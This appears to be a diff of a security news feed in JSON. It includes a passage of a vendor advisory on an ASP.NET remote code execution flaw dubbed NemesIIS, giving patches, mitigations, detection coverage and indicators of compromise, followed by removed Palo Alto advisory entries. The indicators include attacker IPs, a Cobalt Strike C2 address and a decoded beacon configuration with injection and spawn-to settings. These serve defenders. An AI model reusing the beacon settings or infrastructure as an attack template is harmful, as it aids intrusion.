4.7.4152.0 Windows Server 2016 4.8 KB5137295 4.8.4813.0 Windows Server 2019 3.5 and 4.6.2 / 4.7 / 4.7.1 / 4.7.2 KB5137290 2.0.50727.9077 and 4.7.4152.0 Windows Server 2019 3.5 and 4.8 KB5137289 2.0.50727.9077 and 4.8.4813.0 Windows Server 2022 3.5 and 4.8 KB5137287 2.0.50727.9192 and 4.8.4813.0 Windows Server 2022 3.5 and 4.8.1 KB5137284 2.0.50727.9192 and 4.8.9366.0 Windows Server 2025 3.5 and 4.8.1 KB5137282 2.0.50727.9192 and 4.8.9366.0 Organizations should use Microsoft’s advisory to select updates for Windows client systems and any other affected combinations. Organizations unable to patch immediately should configure the custom rules in Microsoft’s Azure Web Application Firewall guidance for their Azure Front Door, Azure Application Gateway, or Application Gateway for Containers deployment. Select the instructions matching the service and ruleset version. These rules target known exploitation patterns and provide supplementary protection while security updates are deployed; they are not a substitute for patching. For the latest affected-product matrix, security updates, and remediation guidance, refer to Microsoft’s security advisory . Rapid7 customers Exposure Command, Vulnerability Management, and Nexpose Exposure Command, Vulnerability Management, and Nexpose customers can assess exposure to CVE-2026-142748 with authenticated vulnerability checks available in the December 8, 2026 content release. Intelligence Hub Customers leveraging Rapid7’s Intelligence Hub can access Suricata and Sigma detection rules for CVE-2026-142748. InsightIDR and Managed Detection and Response InsightIDR and Managed Detection and Response customers have existing detection coverage through Rapid7's expansive library of detection rules. Rapid7 recommends installing the Insight Agent on all applicable hosts to ensure visibility into suspicious processes and proper detection coverage. The following detection rules are deployed and alerting on activity related to exploitation: Webshell - Discovery and User Enumeration Webshell - Commands Launched by Webserver Webshell - IIS Spawns CMD For Reconnaissance Indicators of compromise IP addresses Threat actor source IP addresses: 38.107.226[.]234 23.166.88[.]228 68.168.29[.]23 67.220.72[.]79 23.166.88[.]28 38.114.120[.]119 38.91.106[.]108 38.75.137[.]171 68.168.29[.]21 23.166.88[.]129 169.197.142[.]15 67.220.73[.]34 38.143.66[.]60 67.220.85[.]202 68.164.5[.]119 38.91.107[.]112 91.224.92[.]155 211.167.49[.]15 104.248.167[.]239 64.227.29[.]56 Cobalt Strike beacon C2: 38.33.137[.]165 Cobalt Strike config Beacon Version: Cobalt Strike 4.4 Payload Type: windows-beacon_http-reverse_http License ID: 987654321 [C2 & Network] Server: 38.33.137[.]165 Port: 21053 GET URI: /Swagger/Display/ver2/v9.26/cloud/2A8GE POST URI: /Swagger/Define/ver2/v4.01/cloud/XLNZ7 User-Agent: Mozilla/5.0 (Windows; U; Windows NT 5.1; fr; rv:1.9.2) Gecko/20100115 Firefox/3.6 Sleep / Jitter: 3000ms (18% jitter) Max Get Size: 16777854 Proxy Type: 2 (IE settings) [HTTP Traffic Artifacts] GET Headers: Accept: application/xhtml+xml, image/*, application/xml Accept-Language: sv-fi Accept-Encoding: gzip, * Cookie: 8VN_9UCLRGUJLNXY5V9DBPGQ9GRK18AKHEBY=<XOR + NetBIOS uppercase Metadata> POST Headers: Accept: application/json, application/xhtml+xml, application/xml Accept-Language: it Accept-Encoding: identity, br POST Parameter: _SAGVRQVD=<XOR + Base64URL SessionId> [Host & Injection Behavior] SpawnTo (x64): %windir%\\sysnative\\werfault.exe SpawnTo (x86): %windir%\\syswow64\\svchost.exe -k wksvc Inject Perms: PAGE_READWRITE (initial) -> PAGE_EXECUTE_READ (final) Inject Method: NtMapViewOfSection + RtlUserThreadStart / LoadLibraryA Stage Cleanup: Enabled (bStageCleanup = 1) File hashes Wmdrb Sha256: 49802358d111c1e28a9919f50cc3e42f146381ec27bf3135c32035866ff3f377 Sha1: 184c24db0ae29cc0411c4e69675a94f40c16c224 MD5: 46c4c75c8187157b3ba1fdfa649a0ed0 User Agents Nemesiis-cve-2026-142748-weaponized NemesIIS-PoC NemesIIS-Killworld-Go/1.0 NemesIIS-Key-Go/1.0 Updates December 9, 2026 : Initial publication. December 9, 2026 : Added Intelligence Hub coverage. December 9, 2026 : Added the Rapid7 observed exploitation and Indicators of compromise section, added InsightIDR and Managed Detection and Response coverage. December 9, 2026 : Updated Overview section to reflect CVE addition to CISA KEV. December 11, 2026 : Updated IOCs with new IPs and User Agents. December 11, 2026 : Corrected an IOC, changing 67.220.7[.]79 to become 67.220.72[.]79 .",
     "summary_excerpt": "Overview On December 8, 2026, Microsoft published a security advisory for CVE-2026-142748 , a critical code injection vulnerability affecting ASP.NET on Microsoft .NET Framework. The vulnerability, dubbed NemesIIS, has a CVSSv3.1 score of 9.8 and is classified as improper control of generation of code ( CWE-94 ). An unauthenticated attacker can send a specially crafted HTTP request to an affected application that uses ASP.NET runtime compilation, and execute code with the permissions of the web application, without user interaction. CVE-2026-142748 was added to CISA KEV on December 9, 2026. Th",
     "threat_actors": [],
     "title": "NemesIIS (CVE-2026-142748): Critical Unauthenticated Remote Code Execution In Microsoft .NET Framework"
@@ -29099,7 +29256,7 @@
     ],
     "document_form": "single_story",
     "first_seen_at": "2026-12-09T06:08:53.277887+09:00",
-    "heat_score": 54.0,
+    "heat_score": 37.5,
     "permalink_id": "article-url-95b9f1abb14aefe7510b9389",
     "primary_category": "vulnerability",
     "public_article_id": "url:95b9f1abb14aefe7510b9389",
@@ -43869,7 +44026,7 @@
     "cves": [],
     "document_form": "single_story",
     "first_seen_at": "2026-12-05T02:52:36.375691+09:00",
-    "heat_score": 32.5,
+    "heat_score": 9.75,
     "permalink_id": "article-url-4d07923c5644be82e45b06f1",
     "primary_category": "cryptography",
     "public_article_id": "url:4d07923c5644be82e45b06f1",
@@ -43893,7 +44050,7 @@
     ],
     "document_form": "single_story",
     "first_seen_at": "2026-12-05T02:52:49.772696+09:00",
-    "heat_score": 27.5,
+    "heat_score": 8.25,
     "permalink_id": "article-url-585bd76aa0a2dc22a7c16cfb",
     "primary_category": "vulnerability",
     "public_article_id": "url:585bd76aa0a2dc22a7c16cfb",
@@ -182933,308 +183090,5 @@
     "summary_excerpt": "The cybercrime group Qilin has emerged as the world's most active ransomware affiliate program, claiming at least 365 victim organizations in the past three months alone. But even top Russian hackers make operational security mistakes, and the administrator of Qilin has made a few key missteps over the last decade that all point to a 36-year-old man living in St. Petersburg, Russia.",
     "threat_actors": [],
     "title": "Who Runs the Ransomware Group Qilin?"
-  },
-  {
-    "ai_relevance": "none",
-    "canonical_url": "https://security.paloaltonetworks.com/CVE-2026-0328",
-    "cves": [
-      "CVE-2026-0328"
-    ],
-    "document_form": "single_story",
-    "first_seen_at": "2026-11-12T03:08:52.890762+09:00",
-    "heat_score": 11.25,
-    "permalink_id": "article-url-d0648c8b95c645b0926e3e83",
-    "primary_category": "vulnerability",
-    "public_article_id": "url:d0648c8b95c645b0926e3e83",
-    "public_tags": [
-      {
-        "color_family": "neutral",
-        "key": "vulnerability",
-        "label": "Vulnerability"
-      }
-    ],
-    "published_at": "2026-11-12T02:00:00+09:00",
-    "published_at_future_suppressed": false,
-    "security_relevance": "primary",
-    "seen_in_kev": false,
-    "source_class": "topic_rss",
-    "source_name": "Palo Alto Security Advisories",
-    "summary": null,
-    "summary_excerpt": null,
-    "threat_actors": [],
-    "title": "CVE-2026-0328 PAN-OS: User Impersonation through GlobalProtect Portal (Severity: LOW)"
-  },
-  {
-    "ai_relevance": "none",
-    "canonical_url": "https://security.paloaltonetworks.com/PAN-SA-2026-0014",
-    "cves": [],
-    "document_form": "bulletin",
-    "first_seen_at": "2026-11-12T03:08:52.011880+09:00",
-    "heat_score": 7.31,
-    "permalink_id": "article-url-507b1261123c0a3b15214da9",
-    "primary_category": "vulnerability",
-    "public_article_id": "url:507b1261123c0a3b15214da9",
-    "public_tags": [
-      {
-        "color_family": "neutral",
-        "key": "vulnerability",
-        "label": "Vulnerability"
-      }
-    ],
-    "published_at": "2026-11-12T02:00:00+09:00",
-    "published_at_future_suppressed": false,
-    "security_relevance": "primary",
-    "seen_in_kev": false,
-    "source_class": "topic_rss",
-    "source_name": "Palo Alto Security Advisories",
-    "summary": null,
-    "summary_excerpt": null,
-    "threat_actors": [],
-    "title": "PAN-SA-2026-0014 Chromium: Monthly Vulnerability Update (November 2026) (Severity: HIGH)"
-  },
-  {
-    "ai_relevance": "none",
-    "canonical_url": "https://security.paloaltonetworks.com/CVE-2026-0325",
-    "cves": [
-      "CVE-2026-0325"
-    ],
-    "document_form": "single_story",
-    "first_seen_at": "2026-11-12T03:08:51.189673+09:00",
-    "heat_score": 11.25,
-    "permalink_id": "article-url-409bf1b4f3daa61e3025e2cb",
-    "primary_category": "vulnerability",
-    "public_article_id": "url:409bf1b4f3daa61e3025e2cb",
-    "public_tags": [
-      {
-        "color_family": "neutral",
-        "key": "vulnerability",
-        "label": "Vulnerability"
-      }
-    ],
-    "published_at": "2026-11-12T02:00:00+09:00",
-    "published_at_future_suppressed": false,
-    "security_relevance": "primary",
-    "seen_in_kev": false,
-    "source_class": "topic_rss",
-    "source_name": "Palo Alto Security Advisories",
-    "summary": null,
-    "summary_excerpt": null,
-    "threat_actors": [],
-    "title": "CVE-2026-0325 PAN-OS: GlobalProtect Authorization Bypass Vulnerability (Severity: LOW)"
-  },
-  {
-    "ai_relevance": "none",
-    "canonical_url": "https://security.paloaltonetworks.com/CVE-2026-0330",
-    "cves": [
-      "CVE-2026-0330"
-    ],
-    "document_form": "single_story",
-    "first_seen_at": "2026-11-12T03:08:50.361985+09:00",
-    "heat_score": 11.25,
-    "permalink_id": "article-url-003a65a23e3e76d0ee6632bd",
-    "primary_category": "vulnerability",
-    "public_article_id": "url:003a65a23e3e76d0ee6632bd",
-    "public_tags": [
-      {
-        "color_family": "neutral",
-        "key": "vulnerability",
-        "label": "Vulnerability"
-      }
-    ],
-    "published_at": "2026-11-12T02:00:00+09:00",
-    "published_at_future_suppressed": false,
-    "security_relevance": "primary",
-    "seen_in_kev": false,
-    "source_class": "topic_rss",
-    "source_name": "Palo Alto Security Advisories",
-    "summary": null,
-    "summary_excerpt": null,
-    "threat_actors": [],
-    "title": "CVE-2026-0330 PAN-OS: Authenticated Remote Code Execution (RCE) in Panorama (Severity: MEDIUM)"
-  },
-  {
-    "ai_relevance": "none",
-    "canonical_url": "https://security.paloaltonetworks.com/CVE-2026-0327",
-    "cves": [
-      "CVE-2026-0327"
-    ],
-    "document_form": "single_story",
-    "first_seen_at": "2026-11-12T03:08:49.540269+09:00",
-    "heat_score": 11.25,
-    "permalink_id": "article-url-9cbdf3cbfaeafc10e1dd2e71",
-    "primary_category": "vulnerability",
-    "public_article_id": "url:9cbdf3cbfaeafc10e1dd2e71",
-    "public_tags": [
-      {
-        "color_family": "neutral",
-        "key": "vulnerability",
-        "label": "Vulnerability"
-      }
-    ],
-    "published_at": "2026-11-12T02:00:00+09:00",
-    "published_at_future_suppressed": false,
-    "security_relevance": "primary",
-    "seen_in_kev": false,
-    "source_class": "topic_rss",
-    "source_name": "Palo Alto Security Advisories",
-    "summary": null,
-    "summary_excerpt": null,
-    "threat_actors": [],
-    "title": "CVE-2026-0327 PAN-OS: Privilege Escalation Vulnerability in GlobalProtect (Severity: LOW)"
-  },
-  {
-    "ai_relevance": "none",
-    "canonical_url": "https://security.paloaltonetworks.com/CVE-2026-0329",
-    "cves": [
-      "CVE-2026-0329"
-    ],
-    "document_form": "single_story",
-    "first_seen_at": "2026-11-12T03:08:48.668727+09:00",
-    "heat_score": 11.25,
-    "permalink_id": "article-url-3c4f36fc2780da0f2ffe71bd",
-    "primary_category": "vulnerability",
-    "public_article_id": "url:3c4f36fc2780da0f2ffe71bd",
-    "public_tags": [
-      {
-        "color_family": "neutral",
-        "key": "vulnerability",
-        "label": "Vulnerability"
-      }
-    ],
-    "published_at": "2026-11-12T02:00:00+09:00",
-    "published_at_future_suppressed": false,
-    "security_relevance": "primary",
-    "seen_in_kev": false,
-    "source_class": "topic_rss",
-    "source_name": "Palo Alto Security Advisories",
-    "summary": null,
-    "summary_excerpt": null,
-    "threat_actors": [],
-    "title": "CVE-2026-0329 PAN-OS: Buffer Overflow Vulnerability (Severity: MEDIUM)"
-  },
-  {
-    "ai_relevance": "none",
-    "canonical_url": "https://security.paloaltonetworks.com/CVE-2026-0326",
-    "cves": [
-      "CVE-2026-0326"
-    ],
-    "document_form": "single_story",
-    "first_seen_at": "2026-11-12T03:08:47.845416+09:00",
-    "heat_score": 11.25,
-    "permalink_id": "article-url-5d9217952ceba528582cff98",
-    "primary_category": "vulnerability",
-    "public_article_id": "url:5d9217952ceba528582cff98",
-    "public_tags": [
-      {
-        "color_family": "neutral",
-        "key": "vulnerability",
-        "label": "Vulnerability"
-      }
-    ],
-    "published_at": "2026-11-12T02:00:00+09:00",
-    "published_at_future_suppressed": false,
-    "security_relevance": "primary",
-    "seen_in_kev": false,
-    "source_class": "topic_rss",
-    "source_name": "Palo Alto Security Advisories",
-    "summary": null,
-    "summary_excerpt": null,
-    "threat_actors": [],
-    "title": "CVE-2026-0326 PAN-OS: Buffer Overflow Vulnerability in Protocol and Service Processing (Severity: LOW)"
-  },
-  {
-    "ai_relevance": "none",
-    "canonical_url": "https://security.paloaltonetworks.com/CVE-2026-0331",
-    "cves": [
-      "CVE-2026-0331"
-    ],
-    "document_form": "single_story",
-    "first_seen_at": "2026-11-12T03:08:47.027734+09:00",
-    "heat_score": 11.25,
-    "permalink_id": "article-url-f1a86ba0d053f89d96a06671",
-    "primary_category": "vulnerability",
-    "public_article_id": "url:f1a86ba0d053f89d96a06671",
-    "public_tags": [
-      {
-        "color_family": "neutral",
-        "key": "vulnerability",
-        "label": "Vulnerability"
-      }
-    ],
-    "published_at": "2026-11-12T02:00:00+09:00",
-    "published_at_future_suppressed": false,
-    "security_relevance": "primary",
-    "seen_in_kev": false,
-    "source_class": "topic_rss",
-    "source_name": "Palo Alto Security Advisories",
-    "summary": null,
-    "summary_excerpt": null,
-    "threat_actors": [],
-    "title": "CVE-2026-0331 PAN-OS: Sensitive Information Disclosure Vulnerability (Severity: MEDIUM)"
-  },
-  {
-    "ai_relevance": "none",
-    "canonical_url": "https://security.paloaltonetworks.com/CVE-2026-0324",
-    "cves": [
-      "CVE-2026-0324"
-    ],
-    "document_form": "single_story",
-    "first_seen_at": "2026-11-12T03:08:46.207268+09:00",
-    "heat_score": 11.25,
-    "permalink_id": "article-url-534bba88cae2f687af7517d0",
-    "primary_category": "vulnerability",
-    "public_article_id": "url:534bba88cae2f687af7517d0",
-    "public_tags": [
-      {
-        "color_family": "neutral",
-        "key": "vulnerability",
-        "label": "Vulnerability"
-      }
-    ],
-    "published_at": "2026-11-12T02:00:00+09:00",
-    "published_at_future_suppressed": false,
-    "security_relevance": "primary",
-    "seen_in_kev": false,
-    "source_class": "topic_rss",
-    "source_name": "Palo Alto Security Advisories",
-    "summary": null,
-    "summary_excerpt": null,
-    "threat_actors": [],
-    "title": "CVE-2026-0324 GlobalProtect App: Incorrect Privilege Management Vulnerability in OPSWAT MetaDefender Endpoint Security SDK on Windows (Severity: MEDIUM)"
-  },
-  {
-    "ai_relevance": "none",
-    "canonical_url": "https://security.paloaltonetworks.com/CVE-2026-0323",
-    "cves": [
-      "CVE-2026-0323"
-    ],
-    "document_form": "single_story",
-    "first_seen_at": "2026-11-12T03:08:45.422266+09:00",
-    "heat_score": 11.25,
-    "permalink_id": "article-url-39bdbe8b9b6d921891a4a8fa",
-    "primary_category": "vulnerability",
-    "public_article_id": "url:39bdbe8b9b6d921891a4a8fa",
-    "public_tags": [
-      {
-        "color_family": "neutral",
-        "key": "vulnerability",
-        "label": "Vulnerability"
-      },
-      {
-        "color_family": "neutral",
-        "key": "cloud_security",
-        "label": "Cloud Security"
-      }
-    ],
-    "published_at": "2026-11-12T02:00:00+09:00",
-    "published_at_future_suppressed": false,
-    "security_relevance": "primary",
-    "seen_in_kev": false,
-    "source_class": "topic_rss",
-    "source_name": "Palo Alto Security Advisories",
-    "summary": null,
-    "summary_excerpt": null,
-    "threat_actors": [],
-    "title": "CVE-2026-0323 Checkov by Prisma Cloud: Server-Side Request Forgery Vulnerability (Severity: LOW)"
   }
 ]
